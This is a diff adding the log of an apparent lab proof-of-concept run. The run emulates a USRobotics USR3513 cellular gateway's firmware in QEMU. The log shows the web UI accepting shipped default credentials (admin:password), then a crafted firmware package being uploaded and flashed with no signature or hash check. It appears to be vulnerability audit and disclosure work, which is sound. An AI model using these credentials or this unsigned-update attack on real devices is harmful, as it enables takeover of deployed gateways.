@@ -1,0 +1,52 @@
+MBR partition 1, type 0x0c, LBA 2048 sectors 4192256 cluster bytes 4096 free clusters 443857
+vendor /init: 235 lines, 6340 bytes; lab block inserted before line 95
+wrote /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/USRobotics/USR3513_Courier_4G_LTE_Cat_1_Cellular_Gateway_FW_0153_Intel___B15-07/_work/rerun/initrd-stage1.cpio.gz: vendor archive 7872512 bytes + lab entries 10148 bytes
+[vm] seen 'B1507-LAB: probe window open' after 56 s
+[*] target http://127.0.0.1:18057  (USR3513 web UI)
+[1] GET /config/index.shtml without credentials
+    < 401
+    < Server: Lightspeed
+    < WWW-Authenticate: Basic realm="Password protected area"
+    < Content-Type: text/html
+    < Content-Length: 4118
+    body: 4118 bytes, sha256 db594b72262ac570... | var login_timeout=600000; // 10 minutes var login_pass = 0; function InactivityTimer(path, delay) { // private instance var var timeout; function logout() { jQuery.ajax({ type: "get", url: "/config/re
+[2] GET /config/index.shtml with a wrong password (admin:wrong-password)
+    < 401
+    < Server: Lightspeed
+    < WWW-Authenticate: Basic realm="Password protected area"
+    < Content-Type: text/html
+    < Content-Length: 4118
+    body: 4118 bytes, sha256 db594b72262ac570... | var login_timeout=600000; // 10 minutes var login_pass = 0; function InactivityTimer(path, delay) { // private instance var var timeout; function logout() { jQuery.ajax({ type: "get", url: "/config/re
+[3] GET /config/index.shtml with the shipped default credentials (admin:password)
+    < 200
+    < Server: Lightspeed
+    < Content-Type: text/html
+    < Content-Length: 10905
+    body: 10905 bytes, sha256 0afdfe84d59ecf80... | var login_timeout=600000; // 10 minutes var login_pass = 0; function InactivityTimer(path, delay) { // private instance var var timeout; function logout() { jQuery.ajax({ type: "get", url: "/config/re
+
+[*] summary: no-credentials=401, wrong-password=401, default-credentials=200
+[4] POST /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/USRobotics/USR3513_Courier_4G_LTE_Cat_1_Cellular_Gateway_FW_0153_Intel___B15-07/_work/rerun/poc_fw.zip to /cgi-bin/upload.py as admin (62614159 bytes)
+    < 200
+    < Server: Lightspeed
+    body: 5189 bytes, sha256 39b66219e065fe86... | var login_timeout=600000; // 10 minutes var login_pass = 0; function InactivityTimer(path, delay) { // private instance var var timeout; function logout() { jQuery.ajax({ type: "get", url: "/config/reboot.html", async: false, username: "wronguser", password: "wrongpass", headers: {"Authorization": "Basic xxx"} }) .done(function () { console.log("********** Success ***********"); }) .fail(function () { console.log("********** Failed ***********"); window.location.href = path || "/"; }); return false; } function reset() { stop(); start(); } function start() { if (!timeout) { timeout = setTimeout
+    sent 62614159 bytes in 89.4 s (0.70 MB/s)
+
+[+] the device accepted the crafted package; the root monitor now runs writefw.sh, which
+    extracts it onto the boot medium (/media/realroot, and /media/realroot/bootp1 when
+    that directory exists) and reboots into it - no signature or hash was ever checked.
+poc_upload.py exit=0
+[vm] waiting for the guest to finish...
+[vm] 60 s: [  148.423127] B1507-LAB: lte57xfw.zip=62614159 fwlog: [Mon Dec 28 17:19:17 GMT 2026] Remove /media/realroot/tmp_fw/image-lspeed-quark.ext3
+[vm] 120 s: [  223.105651] B1507-LAB: lte57xfw.zip=62614159 fwlog: [Mon Dec 28 17:20:33 GMT 2026] Upgraded modules-quark.tgz
+[vm] 180 s: [  223.105651] B1507-LAB: lte57xfw.zip=62614159 fwlog: [Mon Dec 28 17:20:33 GMT 2026] Upgraded modules-quark.tgz
+[vm] 240 s: [  368.555826] B1507-LAB: lte57xfw.zip=62614159 fwlog: [Mon Dec 28 17:22:57 GMT 2026] repairing /medial/realroot
+[vm] 300 s: [  368.555826] B1507-LAB: lte57xfw.zip=62614159 fwlog: [Mon Dec 28 17:22:57 GMT 2026] repairing /medial/realroot
+[vm] 360 s: [  368.555826] B1507-LAB: lte57xfw.zip=62614159 fwlog: [Mon Dec 28 17:22:57 GMT 2026] repairing /medial/realroot
+[vm] 420 s: [  368.555826] B1507-LAB: lte57xfw.zip=62614159 fwlog: [Mon Dec 28 17:22:57 GMT 2026] repairing /medial/realroot
+[vm] 480 s: [  368.555826] B1507-LAB: lte57xfw.zip=62614159 fwlog: [Mon Dec 28 17:22:57 GMT 2026] repairing /medial/realroot
+[vm] 540 s: [  368.555826] B1507-LAB: lte57xfw.zip=62614159 fwlog: [Mon Dec 28 17:22:57 GMT 2026] repairing /medial/realroot
+[vm] 600 s: [  368.555826] B1507-LAB: lte57xfw.zip=62614159 fwlog: [Mon Dec 28 17:22:57 GMT 2026] repairing /medial/realroot
+[vm] 660 s: [  368.555826] B1507-LAB: lte57xfw.zip=62614159 fwlog: [Mon Dec 28 17:22:57 GMT 2026] repairing /medial/realroot
+[vm] 720 s: [  368.555826] B1507-LAB: lte57xfw.zip=62614159 fwlog: [Mon Dec 28 17:22:57 GMT 2026] repairing /medial/realroot
+[vm] qemu exit code 0; started 2026-12-28T17:16:48Z, ended 2026-12-28T17:31:30Z
+[vm] no QEMU process left for /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/USRobotics/USR3513_Courier_4G_LTE_Cat_1_Cellular_Gateway_FW_0153_Intel___B15-07/_work/rerun
